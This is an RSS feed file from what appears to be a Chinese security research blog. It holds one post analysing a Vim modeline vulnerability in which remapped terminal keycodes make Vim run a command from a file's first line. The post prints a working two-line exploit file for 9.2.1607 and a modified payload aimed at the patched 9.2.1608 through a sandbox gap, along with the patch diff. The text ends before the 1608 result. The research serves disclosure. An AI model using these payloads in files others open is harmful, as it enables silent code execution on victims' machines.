@@ -1,0 +1,214 @@
+<?xml version="1.0"?>
+<rss version="2.0">
+    <channel>
+        <title>娃娃团队 • Posts by &#34;vim&#34; tag</title>
+        <link>https://blog.wxl.pw</link>
+        <description>娃娃团队官方博客（娃娃團隊官方部落格）：聚焦資安研究、CVE 漏洞分析、二進位逆向、Linux 與 Node.js 核心底層技術、AI 工具與工程實踐，支援繁簡體中文閱讀。</description>
+        <language>zh-CN</language>
+        <pubDate>Mon, 28 Dec 2026 20:40:12 +0000</pubDate>
+        <lastBuildDate>Mon, 28 Dec 2026 20:40:12 +0000</lastBuildDate>
+        <category>重置</category>
+        <category>Adminer</category>
+        <category>PostgreSQL</category>
+        <category>PDO</category>
+        <category>libpq</category>
+        <category>OpenSSL</category>
+        <category>NUL byte</category>
+        <category>RCE</category>
+        <category>漏洞复现</category>
+        <category>CVE-2026-159651</category>
+        <category>anacron</category>
+        <category>供应链后门</category>
+        <category>恶意代码分析</category>
+        <category>漏洞分析</category>
+        <category>CVE-2026-133554</category>
+        <category>Ash</category>
+        <category>Elixir</category>
+        <category>授权绕过</category>
+        <category>CVE-2026-143665</category>
+        <category>Linux内核</category>
+        <category>BLKSECDISCARD</category>
+        <category>页缓存</category>
+        <category>块设备</category>
+        <category>CVE-2026-159595</category>
+        <category>BlueZ</category>
+        <category>SDP</category>
+        <category>堆越界</category>
+        <category>Cacti</category>
+        <category>nginx</category>
+        <category>PHP-FPM</category>
+        <category>CVE-2026-160227</category>
+        <category>CodeFever</category>
+        <category>TOTP</category>
+        <category>session</category>
+        <category>CVE-2026-145930</category>
+        <category>kTLS</category>
+        <category>page-cache</category>
+        <category>CVE-2026-159443</category>
+        <category>facileManager</category>
+        <category>SQL注入</category>
+        <category>补丁绕过</category>
+        <category>CVE-2026-159194</category>
+        <category>Forgejo</category>
+        <category>Git</category>
+        <category>pull_request_target</category>
+        <category>Actions</category>
+        <category>Gitea</category>
+        <category>CVE-2026-142621</category>
+        <category>Grafana</category>
+        <category>Go</category>
+        <category>数据竞争</category>
+        <category>CVE-2026-159626</category>
+        <category>HAProxy</category>
+        <category>OCSP</category>
+        <category>堆溢出</category>
+        <category>ASan</category>
+        <category>TLS指纹</category>
+        <category>JA4</category>
+        <category>JA3</category>
+        <category>HTTP/2</category>
+        <category>指纹识别</category>
+        <category>CVE-2026-159625</category>
+        <category>Kamailio</category>
+        <category>栈溢出</category>
+        <category>SIP</category>
+        <category>CVE-2026-160222</category>
+        <category>kotori</category>
+        <category>InfluxDB</category>
+        <category>n8n</category>
+        <category>Node.js</category>
+        <category>isolated-vm</category>
+        <category>CVE-2026-75585</category>
+        <category>NASA CryptoLib</category>
+        <category>base64</category>
+        <category>KMC</category>
+        <category>整数截断</category>
+        <category>CVE-2026-142748</category>
+        <category>IIS</category>
+        <category>ASP.NET</category>
+        <category>NetBird</category>
+        <category>Linux</category>
+        <category>TLS 1.3</category>
+        <category>CVE-2026-141128</category>
+        <category>事件驱动</category>
+        <category>CVE-2026-143945</category>
+        <category>V8</category>
+        <category>UAF</category>
+        <category>沙箱逃逸</category>
+        <category>OpenWrt</category>
+        <category>uhttpd</category>
+        <category>libubox</category>
+        <category>越界写</category>
+        <category>Pendlock</category>
+        <category>免杀对抗</category>
+        <category>环境密钥</category>
+        <category>Proxmox</category>
+        <category>spiceterm</category>
+        <category>CVE-2026-157312</category>
+        <category>CVE-2026-157311</category>
+        <category>CVE-2026-157310</category>
+        <category>整数溢出</category>
+        <category>Samba</category>
+        <category>CVE-2026-125632</category>
+        <category>堆越界读</category>
+        <category>DCE/RPC</category>
+        <category>CVE-2026-126983</category>
+        <category>CVE-2026-160967</category>
+        <category>TestLink</category>
+        <category>PHP</category>
+        <category>代码注入</category>
+        <category>安装器</category>
+        <category>CVE-2018-7466</category>
+        <category>CVE-2026-143204</category>
+        <category>CVE-2026-143466</category>
+        <category>Use-After-Rebirth</category>
+        <category>CVE-2026-160591</category>
+        <category>Vim</category>
+        <category>modeline</category>
+        <category>sandbox</category>
+        <category>wolfSSL</category>
+        <category>X509_verify_cert</category>
+        <category>证书链</category>
+        <category>系统</category>
+        <category>更新</category>
+        <category>蓝屏</category>
+        <category>声音</category>
+        <category>网络</category>
+        <category>重装</category>
+        <category>线路</category>
+        <item>
+            <guid isPermalink="true">https://blog.wxl.pw/2026/12/28/vim-160591-modeline-keycode-let-sandbox-bypass/</guid>
+            <title>Vim 9.2.1608 修了 modeline 设键码，sandbox 里的 let &amp;t_xx= 还留着</title>
+            <link>https://blog.wxl.pw/2026/12/28/vim-160591-modeline-keycode-let-sandbox-bypass/</link>
+            <category>漏洞分析</category>
+            <category>CVE-2026-160591</category>
+            <category>Vim</category>
+            <category>modeline</category>
+            <category>sandbox</category>
+            <pubDate>Mon, 28 Dec 2026 20:40:12 +0000</pubDate>
+            <description><![CDATA[ &lt;h2 id=&#34;921608-之后还能不能设键码&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#921608-之后还能不能设键码&#34;&gt;#&lt;/a&gt; 9.2.1608 之后还能不能设键码&lt;/h2&gt;
+&lt;p&gt;12 月 27 日 Vim 发布 9.2.1608，修掉 CVE-2026-160591：一个文件的 modeline 能把终端键码改掉，Vim 自己发给终端的光标位置查询，回来的应答就被当成按键，打开文件的人不用碰键盘，文件第一行的命令就跑了。12 月 28 日 Corgea 已经把补丁 diff 和 tags 文件那条路写成文章，GHSA 里也有完整描述。这篇只补两块：9.2.1607 和 9.2.1608 在同一套假终端下的原始数据，以及 9.2.1608 之后 sandbox 里  &lt;code&gt;let &amp;amp;t_xx=&lt;/code&gt;  仍然能把键码设进去。&lt;/p&gt;
+&lt;a id=&#34;more&#34;&gt;&lt;/a&gt;
+&lt;h2 id=&#34;两行文件打开就执行&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#两行文件打开就执行&#34;&gt;#&lt;/a&gt; 两行文件，打开就执行&lt;/h2&gt;
+&lt;p&gt;9.2.1607 上，下面这个两行文本文件打开就执行（第二行的 ^[ 是 0x1b 字节）：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;!id &amp;gt; /tmp/pwn_1607_marker&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; vim: set &amp;lt;Char-58&amp;gt;=^[[2;2R &amp;lt;C-R&amp;gt;=^[[3 &amp;lt;C-L&amp;gt;=;1R &amp;lt;CR&amp;gt;=^[[&amp;gt;:&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;结果：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;$ cat /tmp/pwn_1607_marker&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;uid=0(root) gid=0(root) groups=0(root)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;第 1 行是 Ex 命令， &lt;code&gt;!id &amp;gt; ...&lt;/code&gt;  就是交给 shell 的。第 2 行是 modeline，把四个键码绑到 Vim 自己会收到的终端应答切片上。整条链没有键盘输入。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798490293485-mnzs5-fig1_chain.png?v=2&#34; alt=&#34;终端应答拼出命令的时序&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;终端回话怎么变成按键&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#终端回话怎么变成按键&#34;&gt;#&lt;/a&gt; 终端回话怎么变成按键&lt;/h2&gt;
+&lt;p&gt;Vim 启动时会往终端发几组查询：光标位置（ &lt;code&gt;ESC[6n&lt;/code&gt; ，连着两次）、设备属性（ &lt;code&gt;ESC[&amp;gt;c&lt;/code&gt; ）、前景色和背景色（ &lt;code&gt;ESC]10;?&lt;/code&gt; 、 &lt;code&gt;ESC]11;?&lt;/code&gt; ）、窗口大小（ &lt;code&gt;ESC[14t&lt;/code&gt; 、 &lt;code&gt;ESC[16t&lt;/code&gt; ）。终端的应答是固定的，光标位置回来  &lt;code&gt;ESC[2;2R&lt;/code&gt; 、 &lt;code&gt;ESC[3;1R&lt;/code&gt; ，DA2 回来  &lt;code&gt;ESC[&amp;gt;41;380;0c&lt;/code&gt; 。&lt;/p&gt;
+&lt;p&gt;Vim 读输入时，先拿 termcode 表（ &lt;code&gt;t_xx&lt;/code&gt;  那些选项和  &lt;code&gt;&amp;lt;F9&amp;gt;&lt;/code&gt; 、 &lt;code&gt;&amp;lt;Char-58&amp;gt;&lt;/code&gt;  这种键名）去匹配，匹配上就把这段字节当成一个键。modeline 改的就是这张表：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;code&gt;&amp;lt;Char-58&amp;gt;&lt;/code&gt;  设成  &lt;code&gt;ESC[2;2R&lt;/code&gt; ，第一份光标应答变成  &lt;code&gt;:&lt;/code&gt; ，进命令行&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;&amp;lt;C-R&amp;gt;&lt;/code&gt;  设成  &lt;code&gt;ESC[3&lt;/code&gt; 、 &lt;code&gt;&amp;lt;C-L&amp;gt;&lt;/code&gt;  设成  &lt;code&gt;;1R&lt;/code&gt; ，第二份光标应答  &lt;code&gt;ESC[3;1R&lt;/code&gt;  拆成 Ctrl-R、Ctrl-L，在命令行里把光标下那一行（第 1 行）插进来&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;&amp;lt;CR&amp;gt;&lt;/code&gt;  设成  &lt;code&gt;ESC[&amp;gt;&lt;/code&gt; ，DA2 应答的头两个字节变成回车，执行  &lt;code&gt;:!id &amp;gt; /tmp/pwn_1607_marker&lt;/code&gt;&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;假终端日志里两个方向的原始字节：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;VIM&amp;gt; ... ESC[6n ... ESC[6n ...&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;TERM&amp;lt; ESC[2;2R&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;TERM&amp;lt; ESC[3;1R&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;VIM&amp;gt; ESC[&amp;gt;c ESC]10;? ESC]11;? ESC[14t ESC[16t&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;TERM&amp;lt; ESC[&amp;gt;41;380;0c&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;h2 id=&#34;1607-和-1608-的实测对照&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#1607-和-1608-的实测对照&#34;&gt;#&lt;/a&gt; 1607 和 1608 的实测对照&lt;/h2&gt;
+&lt;p&gt;同一个文件、同一套 pty harness，两个版本各跑一遍：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;9.2.1607   /tmp/pwn_1607_marker 存在：uid=0(root) gid=0(root) groups=0(root)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9.2.1608   E520: Not allowed in a modeline: &amp;lt;Char-58&amp;gt;=^[[2;2R&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9.2.1608   /tmp/pwn_1607_marker 不存在&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;顺带量了一下默认值（ &lt;code&gt;-u NONE -N&lt;/code&gt; ）：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;root： &lt;code&gt;modeline=0&lt;/code&gt; 、 &lt;code&gt;modelines=5&lt;/code&gt; 、 &lt;code&gt;modelinestrict=1&lt;/code&gt; 、 &lt;code&gt;modelineexpr=0&lt;/code&gt;&lt;/li&gt;
+&lt;li&gt;普通用户： &lt;code&gt;modeline=1&lt;/code&gt; 、 &lt;code&gt;modelines=5&lt;/code&gt; 、 &lt;code&gt;modelinestrict=1&lt;/code&gt; 、 &lt;code&gt;modelineexpr=0&lt;/code&gt;&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;root 下  &lt;code&gt;modeline&lt;/code&gt;  默认是关的（ROOT_UID 分支），所以 root 的实验里要显式  &lt;code&gt;set modeline&lt;/code&gt;  才等价于普通用户的默认语义；普通用户打开文件时 modeline 本来就是开的，而  &lt;code&gt;modelinestrict=1&lt;/code&gt;  也挡不住键码，因为白名单只对非负的选项索引生效。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798490297455-ougv6-fig2_compare.png?v=2&#34; alt=&#34;1607 与 1608 的实测对照&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;921608-改的是-validate_opt_idx&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#921608-改的是-validate_opt_idx&#34;&gt;#&lt;/a&gt; 9.2.1608 改的是 validate_opt_idx&lt;/h2&gt;
+&lt;p&gt;补丁只动了  &lt;code&gt;validate_opt_idx()&lt;/code&gt;  里的两个判断：&lt;/p&gt;
+&lt;figure class=&#34;highlight diff&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;@@ -1683,7 +1683,9 @@ validate_opt_idx(&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;     // Disallow changing some options from modelines.&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;     if (opt_flags &amp;amp; OPT_MODELINE)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;     &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-	if (flags &amp;amp; (P_SECURE | P_NO_ML))&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+	if (opt_idx &amp;lt; 0 || (flags &amp;amp; (P_SECURE | P_NO_ML)))&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;...&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-    if (sandbox != 0 &amp;amp;&amp;amp; (flags &amp;amp; P_SECURE))&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+    if (sandbox != 0 &amp;amp;&amp;amp; (opt_idx &amp;lt; 0 || (flags &amp;amp; P_SECURE)))&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;validate_opt_idx()&lt;/code&gt;  只有一个调用点，在  &lt;code&gt;do_set()&lt;/code&gt;  里（option.c:2959），也就是  &lt;code&gt;:set&lt;/code&gt;  这条路。 &lt;code&gt;&amp;lt;Char-58&amp;gt;&lt;/code&gt;  这种键名的  &lt;code&gt;opt_idx&lt;/code&gt;  是负数，不在 options 表里，补丁前两个判断都只看 flags，所以一路放行。&lt;/p&gt;
+&lt;h2 id=&#34;let-t_xx-走的是另一个入口&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#let-t_xx-走的是另一个入口&#34;&gt;#&lt;/a&gt; let &amp;amp;t_xx= 走的是另一个入口&lt;/h2&gt;
+&lt;p&gt;&lt;code&gt;let &amp;amp;t_k9 = &amp;quot;X&amp;quot;&lt;/code&gt;  不经过  &lt;code&gt;do_set()&lt;/code&gt; 。它从 evalvars.c:1887 调  &lt;code&gt;set_option_value()&lt;/code&gt; ，然后进 option.c:6176 这一段：&lt;/p&gt;
+&lt;figure class=&#34;highlight c&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;11&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;12&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;13&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;14&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;15&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;16&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;17&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;18&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;19&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;20&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;21&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;opt_idx = findoption(name);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt; (opt_idx &amp;lt; &lt;span class=&#34;number&#34;&gt;0&lt;/span&gt;)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;int&lt;/span&gt; key;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt; (STRLEN(name) == &lt;span class=&#34;number&#34;&gt;4&lt;/span&gt; &amp;amp;&amp;amp; name[&lt;span class=&#34;number&#34;&gt;0&lt;/span&gt;] == &lt;span class=&#34;string&#34;&gt;&amp;#x27;t&amp;#x27;&lt;/span&gt; &amp;amp;&amp;amp; name[&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;] == &lt;span class=&#34;string&#34;&gt;&amp;#x27;_&amp;#x27;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;            &amp;amp;&amp;amp; (key = find_key_option(name, FALSE)) != &lt;span class=&#34;number&#34;&gt;0&lt;/span&gt;)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        ...&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        add_termcode(key_name, &lt;span class=&#34;built_in&#34;&gt;string&lt;/span&gt;, FALSE);   &lt;span class=&#34;comment&#34;&gt;// option.c:6196&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        ...&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;keyword&#34;&gt;return&lt;/span&gt; &lt;span class=&#34;literal&#34;&gt;NULL&lt;/span&gt;;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    semsg(_(e_unknown_option_str_2), name);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;else&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    flags = options[opt_idx].flags;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;meta&#34;&gt;#&lt;span class=&#34;meta-keyword&#34;&gt;ifdef&lt;/span&gt; HAVE_SANDBOX&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;comment&#34;&gt;// Disallow changing some options in the sandbox&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt; (sandbox &amp;gt; &lt;span class=&#34;number&#34;&gt;0&lt;/span&gt; &amp;amp;&amp;amp; (flags &amp;amp; P_SECURE))       &lt;span class=&#34;comment&#34;&gt;// option.c:6209-6215&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    ...&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;键码的  &lt;code&gt;opt_idx&lt;/code&gt;  是负数，走 if 分支直接  &lt;code&gt;add_termcode()&lt;/code&gt;  就 return， &lt;code&gt;else&lt;/code&gt;  里的 sandbox 检查碰不到。1608 上实测：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;:sandbox set t_k9=X       → E48: Not allowed in sandbox: t_k9=X&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;:sandbox let &amp;amp;t_k9=&amp;quot;Y&amp;quot;    → 成功，&amp;amp;t_k9 变成 Y&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798490301270-szoci-fig3_paths.png?v=2&#34; alt=&#34;两条设置路径&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;1608-上把链接回去&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#1608-上把链接回去&#34;&gt;#&lt;/a&gt; 1608 上把链接回去&lt;/h2&gt;
+&lt;p&gt;statusline 的  &lt;code&gt;%&amp;#123;...&amp;#125;&lt;/code&gt;  表达式是在 sandbox 里求值的。这一点能直接验证： &lt;code&gt;set statusline=%&amp;#123;writefile([&#39;x&#39;],&#39;/tmp/sb_w&#39;)&amp;#125;&lt;/code&gt;  报 E48，文件没写出来。同一个表达式里写  &lt;code&gt;let &amp;amp;t_xx=&lt;/code&gt;  却能过。&lt;/p&gt;
+&lt;p&gt;于是 1608 上的 modeline 可以改成这样：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;!id &amp;gt; /tmp/pwn_sb6_marker&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; vim: set statusline=%&amp;#123;execute([&amp;quot;let&amp;amp;t_\\xf2\\x3a=&amp;#x27;\\x1b[2;2R&amp;#x27;&amp;quot;,\ &amp;quot;let&amp;amp;t_\\xf2\\x12=&amp;#x27;\\x1b[3&amp;#x27;&amp;quot;,\ &amp;quot;let&amp;amp;t_\\xf2\\x0c=&amp;#x27;;1R&amp;#x27;&amp;quot;,\ &amp;quot;let&amp;amp;t_KA=&amp;#x27;\\x1b[&amp;gt;&amp;#x27;&amp;quot;])&amp;#125;:&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;三个细节：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;code&gt;:set&lt;/code&gt;  会把  &lt;code&gt;\\&lt;/code&gt;  还原成一个  &lt;code&gt;\&lt;/code&gt; ，文件里写  &lt;code&gt;\\xf2&lt;/code&gt; ，选项里的字符串是  &lt;code&gt;\xf2&lt;/code&gt; ，Vim 字符串字面量再把它变成 0xF2 字节&lt;/li&gt;
+&lt;li&gt;键名固定 4 字节： &lt;code&gt;t_&lt;/code&gt;  加  &lt;code&gt;0xF2&lt;/code&gt;  加  &lt;code&gt;0x3a&lt;/code&gt; （冒号）正好对上  &lt;code&gt;&amp;lt;Char-58&amp;gt;&lt;/code&gt; ， &lt;code&gt;0x12&lt;/code&gt; 、 &lt;code&gt;0x0c&lt;/code&gt;  对应  &lt;code&gt;&amp;lt;C-R&amp;gt;&lt;/code&gt; 、 &lt;code&gt;&amp;lt;C-L&amp;gt;&lt;/code&gt; ，第四个用  &lt;code&gt;t_KA&lt;/code&gt; （ &lt;code&gt;&amp;lt;kEnter&amp;gt;&lt;/code&gt; ），不用在文件里塞裸 0x0d&lt;/li&gt;
+&lt;li&gt;这条路径要  &lt;code&gt;set modelineexpr&lt;/code&gt; （默认关）和  &lt;code&gt;set nomodelinestrict&lt;/code&gt; （默认开），因为 statusline 不在 modeline 白名单里；键码本身不受白名单管，所以 1607 的原始 PoC 不需要关它&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;1608 上跑出来：&lt;/p&gt;
